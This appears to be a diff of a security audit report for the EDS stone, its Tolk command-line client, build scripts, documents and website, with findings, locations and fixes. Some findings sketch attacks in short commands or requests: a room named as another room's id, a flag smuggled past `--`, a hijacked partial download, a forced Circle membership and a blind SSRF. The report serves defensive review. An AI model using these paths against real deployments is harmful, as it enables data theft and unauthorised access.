+- What: Measured against the three tasks. **Outside them:** everything of a room which is not its files (making and administering rooms, members, trust levels, invitations and their QR code, `rooms.go` beyond what a file command needs to name where a file lies), the chamber code (the `e2e` package, `service/chamber.go` and `device.go`, `key create / accept / unlock`, `room new --chamber`, the device memory), the chat (`tolk chat`, the chat pane of the TUI), the features (calendar, plans, location, calls and presence), the QR code and the invitation flows, and the account acts which belong to them. Most Tolk rows of this file lie in that code: R9-E2E-1 to R9-E2E-5 (the halves of Tolk), R9-TOLK-2, parts of R9-TOLK-5 and R9-TOLK-8, NAMES-CHAMBER-1, F4-3, F4-4, ACCESS-1c, TEST-1 (the TUI). **Task 1, files:** built (send, get with continue, ls, mkdir, mv, cp, rm, pipes, several stones, JSON, exit codes); its open rows are R9-TOLK-1, R9-TOLK-3, R9-TOLK-4, R9-TOLK-6, CLI-2, T2-1, AUTHZ4-9. **Task 2, monitoring:** built as `tolk status` with `--watch`, status keys and a view of several stones (`internal/status`); it was not reviewed in round 9 and never ran against two real stones (TOLK.md :1070-1072). **Task 3, configuring:** Tolk can read and change the settings of a stone (`Settings`, `ChangeSettings`, the settings screen of the TUI); nothing in it gives a hint for a value which needs the container (`EDS_DB_POOL_SIZE` and the stream limits which must stay below it: R9-HTTP-2), and nothing compares the configuration of a stone, or of several stones on one database, for values which do not fit together (a different next MasterKey source: TOPIC6-6; trusted-proxy lists: OPS4-4; the claim of R9-HTTP-1). Read briefly by the coordinator, not reviewed.
+- Reproduction: Read in the tree.
+- Owner (2026-12-10): Tolk and, in essence, Rune are early proofs of concept, made to find what the stone lacked. Tolk has three tasks and no others: (1) files from the command line, so that files are shared between computers; (2) monitoring: the state of each stone the administrator looks after; (3) configuring: set what can be set through the stone, give hints for what needs the container (the pool of database connections), and find configuration which does not fit together. Tolk works with neither rooms nor chambers and with no features: it has access to the regular files which are saved, and that is all. How Tolk is to support end-to-end encryption is open: there is no design for it yet.
+- To close it: Write the three tasks into TOLK.md as its goals, with "not in Tolk": rooms and their administration, chambers, chat, features, calls. Take the code outside them out of Tolk (or park it on a branch); until there is a design for end-to-end encryption in Tolk, Tolk refuses a chamber and its files. The rows named above then close or shrink. To settle with it: files are stored in a room (a Circle), so how a file command names where a file lies without Tolk "working with rooms" (the names of the rooms the account is in, read only, is the least it needs). The design of end-to-end encryption for Tolk is a topic of its own, with R9-E2E-3 and R9-E2E-4 as its input. Design the third task: which settings Tolk sets, which it only explains (the pool and what hangs on it), and the checks for configuration which does not fit together.
+
+#### R9-TOLK-1: A name which is the id of another room, user or file wins over the id
+
+- Severity: Medium; traced by the reviewer
+- Scope: Tolk; relevance: Fix if cheap
+- Where: eds-cli/internal/service/stone.go :226-247 (`Room`: the name first, then the id), :279-295 (`User`); service/files.go :180-192 (`pick`)
+- What: One who knows the id of the room "Archive" (a former member, say) makes a room named exactly that id and adds the victim, which needs no consent (ACCESS-2): the victim's script `tolk send secret.txt <id of Archive>`, written with ids because the documents and the error of a double name say so, uploads into the attacker's room and ends with 0. The same for an account named like a member id (`tolk add <id> --room finance`) and for a file named like another file's id (`rm`, `get`, `mv`). Shown for rooms on the fake stone; whether the real stone takes a name of the form of a UUID was not run.
+- Reproduction: On the fake stone: a room named as the id of another; `tolk send f <id>`.
+- To close it: An argument of the form of an id, or one which is an id and another object's name, means the id or is refused as ambiguous; an explicit `id:` form.
+
+#### R9-TOLK-2: `tolk mv` between a chamber and another room says "Moved" and leaves the file unreadable or unprotected; with `--output json` nothing tells that content of a chamber came unprotected
+
+- Severity: Medium; traced by the reviewer
+- Scope: Tolk; relevance: Fix if cheap
+- Where: eds-cli/internal/commands/files.go :375-380 (the stone's move, no look at the state of the rooms); commands/transfer.go :428-430, :544-546, :554-555; env.go :179-183
+- What: (a) Shown on the fake stone, each with exit 0: chamber to room, `get` then answers the raw `EDSE` ciphertext; chamber to chamber, the file can no longer be decrypted (the content is bound to the old Circle and key); room to chamber, the file lies in the chamber in clear. (b) The one sign of unprotected content in a chamber is a note, which JSON mode does not print, and the JSON has no field for it: a script whose stone replaced a chamber file with clear text of its choice gets exit 0 and a usual result; in text mode the exit is 0 too.
+- Reproduction: On the fake stone.
+- Owner (2026-12-10): Tolk works with neither rooms nor chambers nor features, only with the regular files which are saved, and how it is to support end-to-end encryption has no design yet (R9-TOLK-9). `tolk mv` and `tolk get` then refuse a chamber, which closes both items.
+- To close it: (a) when the rooms differ and one is a chamber: copy through Tolk and delete, or refuse; (b) `"protected": false` in the JSON and an exit which is not 0 unless `--allow-unprotected`.
+
+#### R9-TOLK-3: A download is continued into any regular file named `<name>.eds-part`
+
+- Severity: Medium; traced by the reviewer
+- Scope: Tolk; relevance: Fix if cheap
+- Where: eds-cli/internal/safefile/safefile.go :137-158 (`Regular`, `Append`: `Lstat().IsRegular()` and `O_NOFOLLOW` only); commands/transfer.go :463-512
+- What: Neither the owner, the mode, the count of links nor an ETag which is not empty is asked for (a tag file of one newline gives a Range without If-Range). In a directory another local user can write, that user puts a part and its tag there: `tolk get` appends the content of the stone to the attacker's file, who reads a plain room's file and chose its first bytes; where hard links to files of others are allowed the part can be a link to a file of the victim. A chamber is safe (the decryption fails). Found by both Tolk reviewers; not run end to end.
+- Reproduction: Not run.
+- To close it: After the open: owner is the user, no bits for group and others, one link; continue only with an ETag; check that `Content-Range` starts where asked.
+
+#### R9-TOLK-4: Acts which can not be undone answer their own question with yes whenever the standard output is no terminal
+
+- Severity: Low; traced by the reviewer
+- Scope: Tolk; relevance: Owner decision
+- Where: eds-cli/internal/commands/targets.go :227-230 (`confirm`); env.go :87-89 (`interactive` needs stdin and stdout to be terminals)
+- What: `tolk rm room/x | tee log`, `tolk user rm bob > out`, `tolk leave ...` and `tolk recovery --remove | cat` at a terminal ask nothing: the question goes to stderr and reads stdin, the standard output has no part in it. That scripts are never asked is documented; `get` does the opposite and refuses to overwrite without `--force`.
+- Reproduction: Read in the code.
+- To close it: Decide by stdin and stderr; where nobody can be asked, `rm`, `user rm`, `leave` and `recovery --remove` need `--yes`.
+
+#### R9-TOLK-5: The container and the agent: a change of the container is read, changed and written without a lock; two logins at once leave an agent which keeps the open container after `tolk logout`; Sessions stay alive on the stone
+
+- Severity: Low; traced by the reviewer
+- Scope: Tolk; relevance: Fix if cheap
+- Where: eds-cli/internal/commands/stones.go :192-217 (`change`), :204; commands/container.go :80-95; commands/account.go :357-370; config/config.go :264-275; agent/agent.go :87-95, :145-190, :211-217, :226-248; agent/spawn.go :95-97; commands/targets.go :35
+- What: (a) `change()` opens a copy, may wait minutes at a prompt or a request, and writes its copy back: `tolk accept` waiting at a prompt while `tolk key create` or `register stone` ends in another terminal removes the new stone, passphrase or account key (with R9-E2E-5 (e) that can be the only copy of the chamber keys); `file.Container` is used without the nil check, a panic if the file was replaced meanwhile. Found by both Tolk reviewers. (b) `tolk passphrase` changes the passphrase on the stone first and keeps the new one only if the seal and the save work: with `--passphrase-stdin` from a generator a failed save locks the account out unless it has a recovery code. (c) A `config.json` whose nonce is not 12 bytes makes `gcm.Open` panic (reproduced by the reviewer), and the iterations have no upper bound. (d) The start of the agent is ping, remove, bind without a lock: of two `tolk login` at once the second removes the socket of the first, which keeps the decrypted container in memory out of reach, for ever without `--lifetime`; `tolk logout` stops the other and says "the container is locked". (e) The agent holds its one mutex over the login at the stone: a slow stone stalls every other request, `ping` and so every command, for up to 60 s. (f) `Stop()` logs out without the decision for plain http, the `load` operation drops tokens of changed or removed stones without a logout, one 15 s deadline covers all stones in a row, and only SIGINT is handled: the Session stays valid on the stone in each case.
+- Reproduction: (c) reproduced by the reviewer; the races not.
+- To close it: A lock on the configuration for the whole change (or compare the sealed blob before the write); say after a failed save that the stone has the new passphrase; check the nonce and cap the iterations; a lock file for the life of the agent; log in outside the mutex; log out in `load` and on SIGTERM.
+
+#### R9-TOLK-6: Scripts are told success where a part failed: `tolk chat --plain` drops the rest of its input after a line over 100 KiB, `--` does not end the flags, and a download of the TUI is written under its final name
+
+- Severity: Low; traced by the reviewer
+- Scope: Tolk; relevance: Fix if cheap
+- Where: eds-cli/internal/commands/chat.go :320-345; env.go :197-212 (`parse`); tui/io.go (~:413-495); commands/transfer.go :709, :724
+- What: (a) `scanner.Err()` is never looked at: input of "first", a line of 200 KiB and "last" sends one message and ends with 0 and nothing on stderr (shown); a connection which closes cleanly while the input is read leaves the rest unsent, exit 0. (b) `parse` runs the flag parser again on what follows each positional: `tolk rm -- room/a --yes` sets `yes` (shown), so a word of an attacker in `tolk rm -- "$a" "$b"` is a flag. (c) The TUI writes a download straight to its final name and removes it only on an error which is returned: leaving the program mid-way leaves a cut file under the final name (`tolk get` uses `.eds-part`); an upload of the TUI which is left mid-way keeps its registered entry in the room, as the cleanup uses the context which was cancelled (the same slip in the cleanup of `cp`).
+- Reproduction: (a) and (b) shown by the reviewer in a copy.
+- To close it: (a) fail when the scanner failed or the connection was lost before the end of the input; (b) remember that `--` was seen; (c) a part name and a rename, a fresh context for the cleanup.
+
+#### R9-TOLK-7: A stone or a proxy which stalls can hang Tolk: WebSocket writes have no deadline, the CONNECT to a proxy does not follow its context, and the paging loops trust the stone
+
+- Severity: Low; traced by the reviewer
+- Scope: Tolk; relevance: Accept (proposal)
+- Where: eds-cli/internal/ws/ws.go :243-258, :380-418, :453-456, :527-534; client/api.go :521-540 (`List`); client/features.go (`AllEntries`); socket/socket.go :339-354 (`All`)
+- What: (a) A stone which sends pings and stops reading blocks the pong inside `writeFrame` with the mutex held, and `Close()` needs the same mutex, so the client can not end. (b) The write and the read of the CONNECT to the proxy have no deadline; a `socks5://` proxy of the environment is spoken to as an HTTP proxy, so the chat fails where REST works; a proxy setting which can not be read falls back to a direct connection without a word (see T2-1); there is no pong timeout and no read deadline. (c) A stone whose `Records` never match or whose pages are always full makes the client loop and grow until it is killed; the 101 answer and the request to the agent are not bounded either.
+- Reproduction: Not run.
+- To close it: A write deadline per frame and a close of the connection when the lock can not be had; the deadline of the context before the CONNECT; refuse or support SOCKS; cap the pages and ask for positions which rise.
+
+#### R9-TOLK-8: Small items of Tolk
+
+- Severity: Info; traced by the reviewer
+- Scope: Tolk; relevance: Fix if cheap
+- Where: eds-cli/internal/safefile/safefile.go :256-263; cmd/tolk/main.go :28-33; commands/container.go :107, :132; commands/transfer.go :226, :320-338, :437, :469-470, :558; e2e/e2e.go :553, :629; secureurl; service/chamber.go :111-121, stone.go :176-188; socket/socket.go :193-216; address/address.go :58; ws/ws.go; clean; eds-cli/build.sh :44-51
+- What: (a) `TOLK_MAX_DOWNLOAD=nan` or `--max-size nan` means "no limit" and `1e-5` a limit of 0 bytes (reproduced). (b) Ctrl+C at a passphrase prompt of `init`, `login` or `register` ends Tolk with the echo off; in commands which hold the signal it does nothing until Enter. (c) `login --lifetime -5m` is "until logout" without an error. (d) `c.note(i18n.T(...))` passes text which is formatted already as the format: a `%` in a file name prints `%!d(MISSING)`. (e) The fan-out reads the whole pipe after every upload has failed; a chamber file is downloaded whole before the missing key is found. (f) `Atoi` errors ignored and the key version cut to 32 bits in the content header; a number such as `1e999` in `circleKey` is a chamber to Rune and not to Tolk (reasoned, not run). (g) `secureurl.Allow` in the agent only grows. (h) `keys.memberID`, the token and the lists of rooms and users are read and written without a lock beside a chat goroutine (the race detector was silent in the tests). (i) A request which registers between a clean close and `close(done)` waits for its context. (j) A path ending in an escaped backslash and a slash is refused. (k) Close codes are not checked and a second close frame can be sent. (l) No secret is wiped in memory and `protectMemory` does nothing on macOS and Windows. (m) Zero-width and filler characters pass `clean` (look-alikes only, no control of the terminal). (n) `build.sh`: no `-buildvcs=false`, `GOFLAGS` and `GOTOOLCHAIN` inherited, `SHA256SUMS` left out in silence when no tool for it exists, nothing signed; bash completion runs the path typed. (o) `remove stone` leaves `device-<hex>.bin`. (p) `tolk about` (service/rune.go :142) still says a chamber does not hide file names. (q) `TestTheAgentTakesTheDecisionOfTheRequestNotItsEnvironment` (agent/allowhttp_test.go :55) fails with HTTP 403 when `HTTP_PROXY` is set in the environment of the run, as its request to `http://0.0.0.0:<port>` then goes through that proxy; it passes without the variables (seen by the coordinator on 2026-12-10).
+- Reproduction: (a) reproduced by the reviewer.
+- To close it: Each is a line or two.
+
+#### R9-OPS-1: `eds.sh` speaks plain HTTP to the stone only, so it can not start, see or key a stone which serves HTTPS, the setup RUNNING.md gives for it
+
+- Severity: Medium; read in the code again by the coordinator
+- Scope: Operations and build; relevance: Fix if cheap
+- Where: eds.sh :398-402 (`edsVersion`), :1113-1135 (`waitForEds`), :1390 (`masterkey load`), :1426 (`masterkey rotate`), :1003 (passes `EDS_TLS_CERT` and `EDS_TLS_KEY` into the container); RUNNING.md :1225-1233, :1286
+- What: Every request of `eds.sh` goes to `http://localhost:${PORT}`. With the certificate set the stone answers plain HTTP with 308 or 426, or has no plain port: `eds.sh start` prints dots for 60 s and ends with "EDS did not start within 60 seconds", the claim code of a new stone is not shown, `status` says the API does not answer, `masterkey load` and `rotate` refuse. It fails closed (nothing secret is sent in clear, it stops at the version request). `EDS_BIND=<address of the LAN>` breaks it the same way. The `stone` script has the logic (`baseUrl`, the pin, `apiPost`), `eds.sh` has none.
+- Reproduction: Read in the code.
+- To close it: Take `baseUrl`, `apiPost` and `localAddress` over from `stone`, or wait on the health port inside the container as `stone` does and say in RUNNING.md that `eds.sh masterkey` needs plain HTTP.
+
+#### R9-OPS-2: The CI build is a weaker gate than the local one and can pass with nothing scanned; it never builds, tests or scans Tolk; its token is not restricted
+
+- Severity: Medium; read in the code again by the coordinator
+- Scope: Operations and build; relevance: Fix if cheap
+- Where: .github/workflows/build.yml :8-9 (`permissions` commented out), :22, :28, :42, :46, :75, :105, :110-142; .circleci/config.yml; RUNNING.md :194-196 ("the same pass/fail rules as the CI Build"); eds.sh :742 (`sbomValidate`, `sbomReportOk`)
+- What: (a) CI runs `grype --fail-on high` on whatever Syft wrote, with none of the checks of `eds.sh` (an SBOM with no components, or an image SBOM in which the libraries inside the uber-jar were not found, is green). (b) No job has `-Pcli`: no `go vet`, no `go test`, no SBOM of Tolk, the client which carries passphrases and chamber keys. (c) The two scanner actions fetch whatever release is current; all actions are on tags (OPS-5). (d) `permissions: contents: read` is commented out, so a push to the main branch runs third-party actions with the default scope of the token (which that is depends on the settings of the repository). (e) `.circleci/config.yml` is a second, weaker CI (a floating image, no SBOM, a fallback cache of `~/.m2`), and the badge of the README points at it. Sound: no secrets are used and the trigger is `pull_request`.
+- Reproduction: Read in the files.
+- To close it: Uncomment `permissions`; pin the actions and the scanners; run the `jq` checks in CI or call `./eds.sh build --sbom` there; a job with Go which runs `mvn -Pcli` and the Tolk scan; retire CircleCI or bring it level.
+
+#### R9-OPS-3: `eds-core` is compiled and unit-tested against Hibernate ORM 6.6.40 and shipped on 7.4.9
+
+- Severity: Low; read in the code again by the coordinator
+- Scope: Operations and build; relevance: Fix if cheap
+- Where: pom.xml :106 (`version.hibernate-core` 6.6.40.Final, managed for all modules), :109-110 ("must match"), :116 (`version.hibernate-core.quarkus` 7.4.9.Final, used in eds-quarkus/pom.xml :35-39 only); eds-core/pom.xml :72 (`provided`)
+- What: The DAO tests of `eds-core` (2156 of them) run on another major version than the one the stone runs on: a difference between the two shows up only in the `eds-quarkus` or FitNesse tests, or in production (R9-DATA-1 is of the kind which depends on it). The Maven SBOM lists 6.6.40, which is not shipped.
+- Reproduction: Read in the poms.
+- To close it: One property for both, or the Quarkus BOM in `eds-core`.
+
+#### R9-OPS-4: The test stones of a build with tests listen on every interface, and need no claim code
+
+- Severity: Low; traced by the reviewer
+- Scope: Operations and build; relevance: Fix if cheap
+- Where: eds-testing/src/test/java/net/haugr/eds/testing/fitnesse/FitNesseSuiteIT.java :82-94 (`java -jar`, `-Deds.test.stone=true`, port 18080, no host); eds-testing/src/test/java/net/haugr/eds/testing/load/TestStone.java :236-247, :303 (`--network host`; the claim code of the PostgreSQL variants as `-Deds.claim.code=` in the arguments)
+- What: During `mvn install` or `./eds.sh build --test` (up to 30 minutes; hours for the load test) anyone in the network of the developer can claim the stone, fill its memory, have it fetch `https:` MasterKey sources or break the build. Only throwaway data is at risk; `flow-gate.sh` binds 127.0.0.1, so this is an oversight. The default host of Quarkus (0.0.0.0) is from the reviewer's knowledge; the launcher sets none (read).
+- Reproduction: Not run.
+- To close it: `-Dquarkus.http.host=127.0.0.1` in both launchers; the claim code through the environment.
+
+#### R9-OPS-5: There is no way to make a release which can be repeated or checked, and the one in the pom probably no longer works
+
+- Severity: Low; traced by the reviewer
+- Scope: Operations and build; relevance: Owner decision
+- Where: pom.xml :52-61, :147, :568-578 (the `release` profile: `oss.sonatype.org`, nexus-staging-maven-plugin 1.7.0); RUNNING.md :92, :191, :1421-1424; accessories/release/ (a README only)
+- What: (a) The profile deploys to OSSRH, which to the reviewer's knowledge was shut down on 2025-06-30 for the Central Portal (not checked online). (b) No `project.build.outputTimestamp`, a floating base image and `apk upgrade`: neither the JARs nor the image can be built again bit for bit. (c) Nothing is signed: not the image archives, not Tolk's `SHA256SUMS`. (d) RUNNING.md says "A release attaches [sbom-gate.txt] to the SBOM files"; no release script exists. (e) The image is moved by `podman save` and `scp` without a checksum step. The website's download button needs this (R9-WEB-1).
+- Reproduction: Read in the files.
+- To close it: `central-publishing-maven-plugin`, `outputTimestamp`, and a release script which records and signs the digests; decide what a 2.0 release consists of (JAR, image, Tolk binaries).
+
+#### R9-OPS-6: Small items of the scripts, the build and RUNNING.md
+
+- Severity: Info; traced by the reviewer
+- Scope: Operations and build; relevance: Fix if cheap
+- Where: eds-quarkus/src/main/rune/META-INF/microprofile-config.properties (no `quarkus.quinoa.ci`); eds.sh :631, :1002-1004, :1310, :1412; accessories/podman/stone :95-97, :1814-1817, :1912; accessories/podman/container-store.sh :40; accessories/podman/Containerfile :34; RUNNING.md :22, :1215-1217, :1457-1458, :2233; pom.xml; .grype.yaml :20; eds-cli/vendor
+- What: (a) Quinoa probably runs `npm install`, not `npm ci`, unless `CI=true`: a release build through `eds.sh` may then write the lock file anew and runs install scripts (from memory of Quinoa's defaults, not checked); the build tools (vite, typescript) are in no scan though they make the bundle which is shipped. (b) `eds.sh` does not pass `EDS_MASTERKEY_URL` from the environment into the container (the `stone` script does): a stone which is locked without a word; `EDS_MASTERKEY_NEXT_URL` is looked for in the environment only, not in `eds.env`. (c) `STONE_BIND=` set but empty gives `-p ":8080:8080"`, every interface (plausible). (d) Paths go unquoted into the systemd unit (a blank breaks it). (e) `head | base64` without pipefail or a check of the length where a MasterKey is made. (f) `container-store.sh clean` runs `podman system reset --force`, which relies on `CONTAINERS_STORAGE_CONF` to stay inside the project; on a remote client (macOS) that variable is not used (plausible, not tried; with OPS-2). (g) `prepareBuilder` never builds or pulls `eds-builder:local` anew, so `--podman` builds run on an ever older JDK image. (h) RUNNING.md: "Without a database it keeps everything in memory" is stale (the stone refuses to start); the usage line leaves out `masterkey generate --next`, `rotate` and `finish`; `eds.env` with `EDS_DB_PASSWORD` and the `pg_dump` file are written with no mode named. (i) Stale entries of the pom (`eds-rest` in dependencyManagement, `dependency-check-maven` configured and never run), `.grype.yaml` speaks of Quarkus 3.40.1.2 while the pom has 3.40.1.1. (j) `go build` with a vendor directory does not check it against `go.sum`, and nothing runs `go mod verify`. (k) `TZ=Europe/Berlin` in the image (R9-DATA-1).
+- Reproduction: Read in the files; (a), (c) and (f) not confirmed.
+- To close it: Each is a line or two.
+
+#### R9-DOC-1 / R6-BBOX-9 / R8-BBOX-7: The README promises more than the stone does: "sees only ciphertext", "every row is sealed", "the MasterKey source, removed after start", "scanned in every build"
+
+- Severity: Medium; read in the code again by the coordinator
+- Scope: Documents; relevance: Owner decision
+- Where: README.md :10-11, :29-30, :33-34, :59-60, :86-89, :113-114, :138-140; accessories/design/README.md :15-16; DOD-LEVELS.md :68; eds-schema.sql; accessories/podman/stone :70, :685, :1237; SECURITY.md :42, :58-61, :550
+- What: (a) "Whoever runs the server sees only ciphertext" and "a dump of its database holds nothing readable" (R6-BBOX-9, now with what the audit of 2026-12-10 read): the database holds in clear the names of accounts, Circles, files and folders outside chambers, display names, media types, sizes, times, who is in which room, the settings of a Member, who invited whom, the Sessions and failed logins, and the graph of replies of the entries; and the running stone holds the MasterKey and sees the content of a room while it handles a request. SECURITY.md says most of it; its own list (:550) still leaves out the account and display names, the settings of a Member, the inviter, the Session rows, the counters of failed logins, the reply graph and the exact sizes. (b) "every row is sealed against change" and "any alteration is detected": 9 of 18 tables carry a seal (settings, members, circles, trustees, invitations, metadata, features, circle_features, entries); not `eds_keys` (R9-CRYPTO-1), `eds_data` and `eds_data_parts` (the content is authenticated, the row is not), `eds_sessions`, `eds_circle_storage` (set to zero it defeats the ceiling), `eds_status_keys` (a row put in reads the status), `eds_masterkey`, `eds_datatypes`, `eds_versions`; a deletion and an old row put back are not seen (R5-CRYPTO-1). (c) "they have the database, but not the MasterKey" and the diagram's "The MasterKey source, removed after start": nothing removes the source, and the default of the project's own `stone` script keeps it as a file on the host (`STONE_MASTERKEY=file`); RUNNING.md :1081 says it with its condition, the README without. With the default setup the System Administrator has both. (d) "an SBOM that is scanned for vulnerabilities in every build": the scan needs `--sbom` or `-Psbom`; "the build fails if the code differs from [openapi.json]": it is a unit test, so not in a build without tests; the findings of the Go standard library are recorded, not failing (OPS-5).
+- Reproduction: Read in the documents and the schema.
+- To close it: State the promise with its bounds in the README (content at rest; in a chamber also in use; what stays readable) and point to SECURITY.md; complete the list of :550; say where the MasterKey source lies by default and what that means.
+
+#### R9-DOC-2: Sentences of the design documents which the code contradicts, and status lines which say "done" of the clients
+
+- Severity: Low; traced by the reviewer
+- Scope: Documents; relevance: Fix if cheap
+- Where: accessories/design/SECURITY.md :92, :173, :284, :301, :308, :337, :465, :497, :499, :542, :555, :556, :606; PASSPHRASE.md :5; TOLK.md :5-7, :40; RUNE.md :5-9, :78-83; README.md :128-134; accessories/podman/Containerfile :63-65
+- What: SECURITY.md: :308 calls trusted proxies "a 2.1 candidate", they are built (`SourceFilter`); :92 "Each administrator may raise" the passphrase floor, only the Stone Administrator can; :542 says the listing of Circles is not stopped by a failing row and :499 the opposite (the code stops it); :555 "Look-alike letters are different names" is false for accounts and Circles (the unique `name_skeleton`); :497 "the one place which reads a name without the row", there are more (TrusteeEntity :98-116); :465 "270 characters" per origin can not be reached under the cap of 256; :606 lists as open what :560-576 mark accepted; :556 "opens one object until the Session ends", the code ends it after 60 minutes at the latest (stricter); :284 and :301: the body pools are sized when the stone starts, not when the setting changes, and a body is copied once, so the heap holds at least twice the count; :337 `EDS_DB_POOL_SIZE` is not strictly "the one source of both"; the management port, which the image opens on 0.0.0.0 (`EXPOSE 9000`), is not named among the safe defaults. PASSPHRASE.md :5 "Status: planned 2026-12-01, nothing built", while the 15 characters and 64 bits are the default of the code. TOLK.md :40 "Keys stay server-side: Tolk needs no crypto for EDS's data" against `eds-cli/internal/e2e`. RUNE.md :5 "done as far as described here" and TOLK.md :5 "done" against their own lists of what was never tried and against what they are: early proofs of concept (owner, 2026-12-10; R9-TOLK-9), and TOLK.md describes rooms and their administration, chambers, chat, features and calls, none of which is among the three tasks of Tolk. README.md "Status" names testing and the findings and not that the work on the clients starts now.
+- Reproduction: Read in the documents and the code by the reviewer.
+- To close it: A pass over SECURITY.md with this list; a status line in RUNE.md, TOLK.md and the README which says what is built, what was tried and what is open.
+
+#### R9-WEB-2: "The server stores what it cannot read" and "no key it can use" hold for a chamber, not for a room
+
+- Severity: Medium; read in the code again by the coordinator
+- Scope: The website; relevance: Owner decision (wording)
+- Where: eds-website/index.html :6, :10, :38, :64, :86, :111; og-card.html :22; og-image.png; eds SECURITY.md :42, :58-61, :74
+- What: In a room the stone unwraps the keys of the Member and the Circle Secret with the MasterKey and the passphrase or Session at every request, and sees the content while it handles it; the names of rooms, people and files, sizes and times are stored readable (R9-DOC-1). The sentence is true of content at rest against one who has the database without the MasterKey, and of a chamber, with the limits of R9-E2E-1 to R9-E2E-4 (and "not protected in Rune, whose code comes from the stone", SECURITY.md :74). "Locked by default, with optional end-to-end encryption" names the chamber without these bounds. The sentence is also in the picture `og-image.png`.
+- Reproduction: Read.
+- Owner (2026-12-10): The focus of the sentence is the data itself, the content of the files, not the metadata; a more precise wording is to be found together. What the audit holds against the sentence is therefore not the names and sizes (a line of fine print can say they stay readable) but the word "cannot": in a room the stone does read the content while a member asks for it, with keys it holds for the length of that request.
+- To close it: Candidates which keep the sentence short and are true of a room too: "The server stores what it cannot read on its own." / "The server stores what it cannot read without you." / "What the server stores, only its members can open."; for the stone card "it holds your data encrypted, and no key it can use without you". One line of fine print in "About": the names of rooms, people and files, sizes and times are kept readable, the content never is. The same change in `og-card.html` and a new `og-image.png`.
+
+#### R9-WEB-1: The website is the page for the day EDS 2.0 is final: what must be true on that day for it to speak the truth, and two sentences which are not true of Tolk and Rune as planned
+
+- Severity: Info; read in the code again by the coordinator
+- Scope: The website; relevance: For the launch of 2.0
+- Where: eds-website/index.html :39-42, :84-86, :99-102, :127, :139; eds/pom.xml :8 (`2.0-SNAPSHOT`); `git tag` (the newest is `release_1.2.0`); eds/README.md :128-134
+- What: (a) The button "Download Stone 2.x" and "Release notes and artifacts are on GitHub" lead to the releases page; the tree is 2.0-SNAPSHOT, the newest tag is release_1.2.0 of 2020, and the README says "The final 1.2 can be downloaded from haugr.net" where the site offers no 1.2 (what the releases page of GitHub holds was not looked up). (b) "Kept by Stone. Read through Rune. Scripted with Tolk." and three cards of the same weight show three products which are there. The stone is complete in its features and in testing; Rune and Tolk came into git on 2026-11-23, are not on the default branch the site links to (`master` has neither), were tried by scripts in headless Chromium and on Linux only, and the work on them starts now. (c) "Raise your own hill" leads to the README of `master`, which describes neither client. (d) Rune: "Just open a browser" (a new production stone can not be claimed from Rune, R9-RUNE-8; no phone, Firefox or Safari has seen it), "Share files, chat, plan and more" in the present tense (calls never ran with a real microphone or camera, reminders are for calls only and miss most of them, R9-RUNE-3). (e) Tolk: "The warden. Watches over Rune and Stone from your terminal": Tolk is a client of stones and reads their status, nothing in it watches Rune; "Built for automation and monitoring": the TUI was never seen on a real screen, Windows and macOS are untried, no binaries exist.
+- Reproduction: Read in both repositories.
+- Owner (2026-12-10): The site is the new page for when EDS 2.0 is finalised, so that nothing it offers exists yet is expected; items (a) to (c) are a list for the launch, not faults. Its wording matters, so (d) and (e) are to be weighed. Tolk has three tasks (files, monitoring, configuring: R9-TOLK-9), which fits "The warden" and "Built for automation and monitoring"; what does not fit is "Watches over Rune and Stone": Tolk watches stones, nothing in it or planned for it watches Rune.
+- To close it: At the launch: a 2.x release behind the button (R9-OPS-5), Rune and Tolk on the branch the links lead to, Rune able to make the first account or a word on the first step. Wording now: Tolk "Watches over your stones from your terminal" (or names its three tasks: files, monitoring, configuring); Rune's list says what will be there on that day. The owner's wording decides.
+
+#### R9-WEB-3: Small items of the website
+
+- Severity: Info; read in the code again by the coordinator
+- Scope: The website; relevance: Fix if cheap
+- Where: eds-website/index.html :111, :132, :152; humans.txt :4, :8; og-card.html; 404.html :14; robots.txt; .idea/, eds-website.iml
+- What: (a) (Withdrawn: `/downloads/publickey.asc` is served by https://haugr.net, HTTP 200 and an OpenPGP public key block, checked on 2026-12-10; the key is kept out of git on purpose. A new deployment of the site from the repository must keep the `downloads/` directory.) (b) `.idea/` and `eds-website.iml` are in git and so probably served. (c) `og-card.html` is served, has no `noindex`, and names Inter and Fraunces without loading them. (d) `og-image.png` is 1.0 MB; no `og:image:width`, `height`, `alt`, `og:site_name` or canonical link. (e) An inline `style=` in 404.html and a `<style>` in og-card.html would break under a `style-src 'self'` policy. (f) `robots.txt` disallows `/cgi-bin/` only. (g) "EDS, or CryptoShare, began in 2016": 2016 is right, the earlier name in the repository is "CWS, Cryptographic Web Store"; "CryptoShare" is nowhere in it. (h) humans.txt "one HTML + one CSS": there are three HTML files. (i) The link to x.com is labelled "Twitter". True as written: Apache 2.0, no telemetry and no account, no trackers and no CDN (no script, no third-party resource, the fonts are served from the site), copyright 2016 to 2026.
+- Reproduction: Read in the repository.
+- To close it: Each is a file or a line.
+
+### Carried over, open or partly fixed
+
+#### AUTH-8: Dummy PBKDF2 for an unknown name uses the current iteration setting, not the account's: timing oracle for names after a change of eds.crypto.pbe.iterations
+
+- Severity: Medium
+- Status: Partly (b4007a18); rest: see details
+- Relevance: Accept
 - Where: AbstractManager.spendThePassphraseCost, CommonDao.findMemberOfHighestPasswordCost
 - Reproduction: With eds.crypto.pbe.iterations raised to 5,000,000 an unknown name took 4.5 s and an older account 0.19 s.
 - To close it: Re-derive with the current count on a successful login (upgrade the account)
 
-### ACCESS-2: A Circle administrator can force any existing Member into a Circle without consent and chooses that Member's Circle secret
+#### CRYPTO-2 / R6-BBOX-16: POST /masterKey reads its source URL before any passphrase check while the stone is locked or unclaimed: blind SSRF, timing oracle, block of the unlock path
 
-- Severity: Medium; CONFIRMED
-- Status: Accepted (small groups: hostile Circle Administrator needed; the Member can leave). code: inviteMember for an existing account still calls addToCircle(found, inviter, trustLevel, request.getSecret()) at once; not re-reported
-- Scope: Backend
-- Relevance: Accept: needs a hostile Circle Administrator; the Member sees the Circle and can leave it
-- Where: ProcessMemberManager.inviteMember -> addToCircle
-- Reproduction: POST /members/inviteMember {newAccountName:"bob", circleId:<own Circle>, secret:<attacker value>} adds bob with no step on his side.
-- To close it: A pending join the Member must accept; no secret for an existing account until accepted
-
-### ACCESS-3 / R5-AUTHZ-8: Every Member sees every account, including pending invitations, the first administrator and who must still change the passphrase
-
-- Severity: Low; CONFIRMED
-- Status: Accepted (small groups: Members know each other; only Members see the list). code: the list branch returns every MemberEntity with firstAdministrator and mustChangePassphrase; rounds 3 and 4 authz list it as known open
-- Scope: Backend
-- Relevance: Accept: Members know each other; only a Member sees the list
